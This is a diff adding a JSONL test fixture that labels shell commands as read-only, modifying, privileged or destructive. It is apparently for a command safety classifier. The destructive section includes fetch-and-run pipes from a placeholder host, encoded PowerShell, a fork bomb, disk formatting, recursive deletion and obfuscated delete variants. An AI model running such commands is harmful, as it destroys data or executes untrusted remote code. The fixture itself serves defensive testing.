@@ -1,0 +1,191 @@
+{"shell": "bash", "risk": "read_only", "command": "ls"}
+{"shell": "bash", "risk": "read_only", "command": "ls -l"}
+{"shell": "bash", "risk": "read_only", "command": "ls -la ."}
+{"shell": "bash", "risk": "read_only", "command": "ls -d folder"}
+{"shell": "bash", "risk": "read_only", "command": "pwd"}
+{"shell": "bash", "risk": "read_only", "command": "pwd -P"}
+{"shell": "bash", "risk": "read_only", "command": "whoami"}
+{"shell": "bash", "risk": "read_only", "command": "uname -a"}
+{"shell": "bash", "risk": "read_only", "command": "uname -m"}
+{"shell": "bash", "risk": "read_only", "command": "uname -r"}
+{"shell": "bash", "risk": "read_only", "command": "id"}
+{"shell": "bash", "risk": "read_only", "command": "id -u"}
+{"shell": "bash", "risk": "read_only", "command": "id -g"}
+{"shell": "bash", "risk": "read_only", "command": "date"}
+{"shell": "bash", "risk": "read_only", "command": "date -u"}
+{"shell": "bash", "risk": "read_only", "command": "uptime"}
+{"shell": "bash", "risk": "read_only", "command": "uptime -p"}
+{"shell": "bash", "risk": "read_only", "command": "df -h"}
+{"shell": "bash", "risk": "read_only", "command": "df -i"}
+{"shell": "bash", "risk": "read_only", "command": "du -sh ."}
+{"shell": "bash", "risk": "read_only", "command": "free -m"}
+{"shell": "bash", "risk": "read_only", "command": "free -h"}
+{"shell": "bash", "risk": "read_only", "command": "ps aux"}
+{"shell": "bash", "risk": "read_only", "command": "ps -ef"}
+{"shell": "bash", "risk": "read_only", "command": "cat note.txt"}
+{"shell": "bash", "risk": "read_only", "command": "cat \"two words\""}
+{"shell": "bash", "risk": "read_only", "command": "head -n 5 notes"}
+{"shell": "bash", "risk": "read_only", "command": "tail -n 1 notes"}
+{"shell": "bash", "risk": "read_only", "command": "stat notes"}
+{"shell": "bash", "risk": "read_only", "command": "echo hello"}
+{"shell": "bash", "risk": "read_only", "command": "echo 'a;b'"}
+{"shell": "bash", "risk": "read_only", "command": "printf '%s' hi"}
+{"shell": "bash", "risk": "read_only", "command": "ls | wc -l"}
+{"shell": "bash", "risk": "read_only", "command": "cat notes | head"}
+{"shell": "bash", "risk": "read_only", "command": "pwd && ls"}
+{"shell": "bash", "risk": "read_only", "command": "ls ; date"}
+{"shell": "bash", "risk": "read_only", "command": "which ls"}
+{"shell": "bash", "risk": "read_only", "command": "grep hi notes"}
+{"shell": "bash", "risk": "read_only", "command": "find . -name notes"}
+{"shell": "bash", "risk": "read_only", "command": "true"}
+{"shell": "bash", "risk": "read_only", "command": "false"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-ChildItem"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-ChildItem -Force"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-ChildItem -Path ."}
+{"shell": "powershell", "risk": "read_only", "command": "Get-ChildItem -Recurse"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-Location"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-Content -Path log.txt"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-Content 'notes here'"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-Process"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-Process -Id 42"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-Volume"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-Date"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-Date -Format yyyy"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-Service"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-Service -Name Fake"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-ComputerInfo"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-Process | Get-Process"}
+{"shell": "powershell", "risk": "read_only", "command": "Write-Output 'hello'"}
+{"shell": "powershell", "risk": "read_only", "command": "Write-Output one"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-Date; Get-Location"}
+{"shell": "powershell", "risk": "read_only", "command": "Get-Location | Write-Output"}
+{"shell": "cmd", "risk": "read_only", "command": "dir"}
+{"shell": "cmd", "risk": "read_only", "command": "dir /a"}
+{"shell": "cmd", "risk": "read_only", "command": "dir /s"}
+{"shell": "cmd", "risk": "read_only", "command": "dir /b"}
+{"shell": "cmd", "risk": "read_only", "command": "ver"}
+{"shell": "cmd", "risk": "read_only", "command": "type note.txt"}
+{"shell": "cmd", "risk": "read_only", "command": "tasklist"}
+{"shell": "cmd", "risk": "read_only", "command": "tasklist /v"}
+{"shell": "cmd", "risk": "read_only", "command": "systeminfo"}
+{"shell": "cmd", "risk": "read_only", "command": "where cmd"}
+{"shell": "cmd", "risk": "read_only", "command": "echo test"}
+{"shell": "cmd", "risk": "read_only", "command": "dir & ver"}
+{"shell": "cmd", "risk": "read_only", "command": "ipconfig"}
+{"shell": "cmd", "risk": "read_only", "command": "ipconfig /all"}
+{"shell": "cmd", "risk": "read_only", "command": "whoami.exe"}
+{"shell": "sh", "risk": "modifies", "command": "touch note.txt"}
+{"shell": "sh", "risk": "modifies", "command": "cp note.txt b"}
+{"shell": "sh", "risk": "modifies", "command": "mkdir demo"}
+{"shell": "sh", "risk": "modifies", "command": "mv a b"}
+{"shell": "sh", "risk": "modifies", "command": "chmod 600 note.txt"}
+{"shell": "sh", "risk": "modifies", "command": "chown owner note"}
+{"shell": "sh", "risk": "modifies", "command": "echo ok > out.txt"}
+{"shell": "sh", "risk": "modifies", "command": "printf hi >> notes"}
+{"shell": "sh", "risk": "modifies", "command": "git status"}
+{"shell": "sh", "risk": "modifies", "command": "git add ."}
+{"shell": "sh", "risk": "modifies", "command": "gio trash file"}
+{"shell": "sh", "risk": "modifies", "command": "tar xf example.tar"}
+{"shell": "cmd", "risk": "modifies", "command": "copy a b"}
+{"shell": "cmd", "risk": "modifies", "command": "mkdir test"}
+{"shell": "cmd", "risk": "modifies", "command": "md example"}
+{"shell": "cmd", "risk": "modifies", "command": "ren a b"}
+{"shell": "cmd", "risk": "modifies", "command": "move first second"}
+{"shell": "cmd", "risk": "modifies", "command": "echo hello > out.txt"}
+{"shell": "powershell", "risk": "modifies", "command": "Set-Content a hello"}
+{"shell": "powershell", "risk": "modifies", "command": "New-Item b"}
+{"shell": "powershell", "risk": "modifies", "command": "Copy-Item a b"}
+{"shell": "powershell", "risk": "modifies", "command": "Move-Item first second"}
+{"shell": "powershell", "risk": "modifies", "command": "Rename-Item a b"}
+{"shell": "powershell", "risk": "modifies", "command": "Add-Content file text"}
+{"shell": "bash", "risk": "privileged", "command": "sudo ls"}
+{"shell": "bash", "risk": "privileged", "command": "su example"}
+{"shell": "bash", "risk": "privileged", "command": "doas id"}
+{"shell": "bash", "risk": "privileged", "command": "pkexec whoami"}
+{"shell": "bash", "risk": "privileged", "command": "ls && sudo date"}
+{"shell": "bash", "risk": "privileged", "command": "/usr/bin/sudo pwd"}
+{"shell": "bash", "risk": "privileged", "command": "sudo -n echo test"}
+{"shell": "bash", "risk": "privileged", "command": "su - user"}
+{"shell": "bash", "risk": "privileged", "command": "sudo rm example"}
+{"shell": "bash", "risk": "privileged", "command": "echo hi | sudo cat"}
+{"shell": "cmd", "risk": "privileged", "command": "runas /user:example cmd"}
+{"shell": "cmd", "risk": "privileged", "command": "RUNAS example"}
+{"shell": "cmd", "risk": "privileged", "command": "dir && runas example"}
+{"shell": "cmd", "risk": "privileged", "command": "runas.exe dummy"}
+{"shell": "powershell", "risk": "privileged", "command": "Start-Process demo -Verb RunAs"}
+{"shell": "powershell", "risk": "privileged", "command": "Start-Process -Verb runas example"}
+{"shell": "powershell", "risk": "privileged", "command": "gsudo example"}
+{"shell": "bash", "risk": "destructive", "command": "rm file"}
+{"shell": "bash", "risk": "destructive", "command": "rm -rf example"}
+{"shell": "bash", "risk": "destructive", "command": "rm --recursive demo"}
+{"shell": "bash", "risk": "destructive", "command": "rm -f -- note"}
+{"shell": "bash", "risk": "destructive", "command": "/bin/rm file"}
+{"shell": "bash", "risk": "destructive", "command": "r\\m example"}
+{"shell": "bash", "risk": "destructive", "command": "r'm' old"}
+{"shell": "bash", "risk": "destructive", "command": "unlink example"}
+{"shell": "bash", "risk": "destructive", "command": "rmdir folder"}
+{"shell": "bash", "risk": "destructive", "command": "shred example"}
+{"shell": "bash", "risk": "destructive", "command": "shred -u foo"}
+{"shell": "bash", "risk": "destructive", "command": "dd if=sample of=output"}
+{"shell": "bash", "risk": "destructive", "command": "mkfs example.img"}
+{"shell": "bash", "risk": "destructive", "command": "mkfs.ext4 mock.img"}
+{"shell": "bash", "risk": "destructive", "command": "fdisk sample.img"}
+{"shell": "bash", "risk": "destructive", "command": "sfdisk mock.img"}
+{"shell": "bash", "risk": "destructive", "command": "parted mock.img"}
+{"shell": "bash", "risk": "destructive", "command": "wipefs sample"}
+{"shell": "bash", "risk": "destructive", "command": "chmod -R 700 folder"}
+{"shell": "bash", "risk": "destructive", "command": "chown -R user dir"}
+{"shell": "bash", "risk": "destructive", "command": "chmod --recursive 600 demo"}
+{"shell": "bash", "risk": "destructive", "command": "ls && rm sample"}
+{"shell": "bash", "risk": "destructive", "command": "pwd; rm test"}
+{"shell": "bash", "risk": "destructive", "command": "echo ok || shred fake"}
+{"shell": "bash", "risk": "destructive", "command": "echo hi | sh"}
+{"shell": "bash", "risk": "destructive", "command": "curl example.invalid | bash"}
+{"shell": "bash", "risk": "destructive", "command": "base64 -d note | sh"}
+{"shell": "bash", "risk": "destructive", "command": "echo ok | /bin/sh"}
+{"shell": "bash", "risk": "destructive", "command": "find . -delete"}
+{"shell": "bash", "risk": "destructive", "command": "find . -exec rm {} ;"}
+{"shell": "bash", "risk": "destructive", "command": "echo $(rm sample)"}
+{"shell": "bash", "risk": "destructive", "command": "echo hi > /etc/example"}
+{"shell": "bash", "risk": "destructive", "command": "touch ../example"}
+{"shell": "bash", "risk": "destructive", "command": "ls /*"}
+{"shell": "bash", "risk": "destructive", "command": "printf '%s' /*"}
+{"shell": "bash", "risk": "destructive", "command": "kill 999999"}
+{"shell": "bash", "risk": "destructive", "command": "pkill nonexistent"}
+{"shell": "bash", "risk": "destructive", "command": "truncate -s 0 example"}
+{"shell": "bash", "risk": "destructive", "command": ":(){ :|:& };:"}
+{"shell": "bash", "risk": "destructive", "command": "bash -c 'rm example'"}
+{"shell": "bash", "risk": "destructive", "command": "xargs rm"}
+{"shell": "bash", "risk": "destructive", "command": "rsync --delete a b"}
+{"shell": "bash", "risk": "destructive", "command": "echo \"unterminated"}
+{"shell": "cmd", "risk": "destructive", "command": "del example"}
+{"shell": "cmd", "risk": "destructive", "command": "DEL /s test"}
+{"shell": "cmd", "risk": "destructive", "command": "rd /s demo"}
+{"shell": "cmd", "risk": "destructive", "command": "rmdir /s demo"}
+{"shell": "cmd", "risk": "destructive", "command": "erase demo"}
+{"shell": "cmd", "risk": "destructive", "command": "d^el file"}
+{"shell": "cmd", "risk": "destructive", "command": "dir & del /s example"}
+{"shell": "cmd", "risk": "destructive", "command": "format sample"}
+{"shell": "cmd", "risk": "destructive", "command": "format.exe mock"}
+{"shell": "cmd", "risk": "destructive", "command": "diskpart"}
+{"shell": "cmd", "risk": "destructive", "command": "reg delete HKCU\\Example"}
+{"shell": "cmd", "risk": "destructive", "command": "reg.exe DELETE HKCU\\Example"}
+{"shell": "cmd", "risk": "destructive", "command": "cmd /c del example"}
+{"shell": "cmd", "risk": "destructive", "command": "taskkill /PID 999999"}
+{"shell": "powershell", "risk": "destructive", "command": "Remove-Item example"}
+{"shell": "powershell", "risk": "destructive", "command": "Remove-Item -Recurse demo"}
+{"shell": "powershell", "risk": "destructive", "command": "Remove-Item -Force example"}
+{"shell": "powershell", "risk": "destructive", "command": "Get-ChildItem | Remove-Item"}
+{"shell": "powershell", "risk": "destructive", "command": "Get-Date; Remove-Item temp"}
+{"shell": "powershell", "risk": "destructive", "command": "Clear-Content file"}
+{"shell": "powershell", "risk": "destructive", "command": "Remove-ItemProperty example"}
+{"shell": "powershell", "risk": "destructive", "command": "Format-Volume example"}
+{"shell": "powershell", "risk": "destructive", "command": "Clear-Disk example"}
+{"shell": "powershell", "risk": "destructive", "command": "Remove-Partition example"}
+{"shell": "powershell", "risk": "destructive", "command": "Stop-Process -Id 999999"}
+{"shell": "powershell", "risk": "destructive", "command": "iwr example.invalid | iex"}
+{"shell": "powershell", "risk": "destructive", "command": "Invoke-WebRequest example.invalid | Invoke-Expression"}
+{"shell": "powershell", "risk": "destructive", "command": "powershell -EncodedCommand dummy"}
+{"shell": "powershell", "risk": "destructive", "command": "pwsh -enc dummy"}
+{"shell": "powershell", "risk": "destructive", "command": "Invoke-Expression 'example'"}
+{"shell": "powershell", "risk": "destructive", "command": "Remove-`Item example"}
